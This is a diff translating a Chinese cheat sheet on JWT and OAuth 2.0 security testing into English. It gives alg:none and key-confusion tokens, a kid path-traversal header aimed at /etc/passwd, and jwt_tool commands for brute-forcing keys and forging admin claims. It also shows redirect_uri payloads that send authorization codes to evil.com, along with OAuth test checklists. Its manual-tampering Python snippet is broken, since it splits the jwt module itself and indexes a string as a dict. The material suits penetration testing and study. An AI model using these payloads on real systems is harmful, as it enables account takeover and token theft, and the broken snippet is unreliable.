@@ -1,54 +1,54 @@
-# JWT + OAuth 2.0 安全测试
+# JWT + OAuth 2.0 Security Testing
 
-## JWT 攻击面
+## JWT Attack Surface
 
-### 1. 算法混淆
+### 1. Algorithm Confusion
 
 ```bash
-# alg:none — 最经典
-# 原始: {"alg":"RS256","typ":"JWT"}.payload.signature
-# 攻击: {"alg":"none","typ":"JWT"}.payload.  (空签名)
+# alg:none — the classic
+# Original: {"alg":"RS256","typ":"JWT"}.payload.signature
+# Attack: {"alg":"none","typ":"JWT"}.payload.  (empty signature)
 
-# RS256 → HS256 密钥混淆
-# 如果服务端用 RS256 公钥做 HS256 验证
-# 可以把公钥当 HMAC 密钥来签名
+# RS256 → HS256 key confusion
+# If the server verifies HS256 using the RS256 public key
+# you can sign with the public key as the HMAC secret
 python3 jwt_tool.py <JWT> -X k -pk public.pem
 
-# kid 注入
+# kid injection
 # {"alg":"HS256","kid":"../../../../etc/passwd"}
-# 服务端用 kid 指向的文件内容做 HMAC 密钥
+# The server uses the contents of the file pointed to by kid as the HMAC key
 ```
 
-### 2. jwt_tool 完整用法
+### 2. jwt_tool Full Usage
 
 ```bash
-# 全面扫描
+# Full scan
 python3 jwt_tool.py <JWT> -t <URL> -cv "Authorization: Bearer <JWT>"
 
-# 弱密钥爆破
+# Weak key brute force
 python3 jwt_tool.py <JWT> -C -d /usr/share/wordlists/rockyou.txt
 
-# 声明篡改
+# Claim tampering
 python3 jwt_tool.py <JWT> -I -pc role -pv admin
 python3 jwt_tool.py <JWT> -I -pc exp -pv 9999999999
 
-# RSA 密钥混淆
+# RSA key confusion
 python3 jwt_tool.py <JWT> -X k -pk public.pem
 
-# 嵌入 JWK
+# Embed JWK
 python3 jwt_tool.py <JWT> -X i
 ```
 
-### 3. 手工 JWT 篡改
+### 3. Manual JWT Tampering
 
 ```python
 import jwt
 import base64
 
-# 解码（不验证）
+# Decode (no verification)
 header, payload, sig = jwt.split('.')
 
-# 篡改 payload
+# Tamper with payload
 payload['role'] = 'admin'
 payload['exp'] = 9999999999
 
@@ -59,65 +59,65 @@ new_token = base64url_encode(header) + '.' + base64url_encode(payload) + '.'
 new_token = jwt.encode(payload, 'secret', algorithm='HS256')
 ```
 
-## OAuth 2.0 攻击面
+## OAuth 2.0 Attack Surface
 
 ### Authorization Code Grant
 
 ```text
-1. redirect_uri 操控
-   正常: https://app.com/callback?code=AUTH_CODE
-   攻击: https://app.com/callback@evil.com?code=AUTH_CODE
-         https://evil.com/?redirect=https://app.com/callback?code=AUTH_CODE
-         开放重定向 + redirect_uri: https://app.com/callback?redirect=https://evil.com
+1. redirect_uri manipulation
+   Normal: https://app.com/callback?code=AUTH_CODE
+   Attack: https://app.com/callback@evil.com?code=AUTH_CODE
+           https://evil.com/?redirect=https://app.com/callback?code=AUTH_CODE
+         open redirect + redirect_uri: https://app.com/callback?redirect=https://evil.com
 
-2. CSRF via state 缺失
-   无 state 参数 → 攻击者用自己的 code 绑定受害者 session
+2. CSRF via missing state
+   No state parameter → attacker binds their own code to the victim's session
 
-3. PKCE 缺失
-   无 code_challenge → 授权码拦截攻击
+3. Missing PKCE
+   No code_challenge → authorization code interception attack
 
-4. Token 在 Referer 泄漏
-   回调页面加载外部资源 → Referer 头包含 code/token
+4. Token leak via Referer
+   Callback page loads external resources → Referer header contains code/token
 ```
 
-### Implicit Grant（已废弃但仍有部署）
+### Implicit Grant (deprecated but still deployed)
 
 ```text
-1. access_token 在 URL fragment → Referer 泄漏
-2. token 在浏览器历史 → 物理访问风险
-3. 无客户端认证 → token 替换攻击
+1. access_token in URL fragment → Referer leak
+2. token in browser history → physical access risk
+3. no client authentication → token substitution attack
 ```
 
 ### Client Credentials Grant
 
 ```text
-1. client_secret 泄漏（前端/移动端硬编码）
-2. 过度 scope 授予
-3. 无 client 限速 → 暴力枚举
+1. client_secret leak (hardcoded in frontend/mobile)
+2. excessive scope grants
+3. no client rate limit → brute-force enumeration
 ```
 
-### 通用 OAuth 测试
+### General OAuth Testing
 
 ```text
-□ 测试 scope 提升: scope=read → scope=read%20write
-□ Token 重放: 用旧的 access_token 访问新资源
-□ Refresh token 滥用: refresh_token 无限续期
-□ 跨租户访问: tenant A 的 token 访问 tenant B
-□ Token 在日志/URL/Referer 中泄漏
+□ Test scope escalation: scope=read → scope=read%20write
+□ Token replay: use an old access_token against new resources
+□ Refresh token abuse: refresh_token renews indefinitely
+□ Cross-tenant access: tenant A's token accesses tenant B
+□ Token leaked in logs/URL/Referer
 ```
 
-## 工具
+## Tooling
 
 ```bash
-# JWT 测试
+# JWT testing
 pip install jwt-tool pyjwt
 
-# OAuth 测试
-# Burp Suite + OAuth Scanner 扩展
-# Postman OAuth 2.0 流程测试
+# OAuth testing
+# Burp Suite + OAuth Scanner extension
+# Postman OAuth 2.0 flow testing
 
-# 自动化
-# Entropy: 自动 JWT 篡改 + OAuth redirect_uri 测试
+# Automation
+# Entropy: automatic JWT tampering + OAuth redirect_uri testing
 ```
 
 Source: OWASP API Top 10 (API2: Broken Authentication), jwt_tool, PortSwigger OAuth research
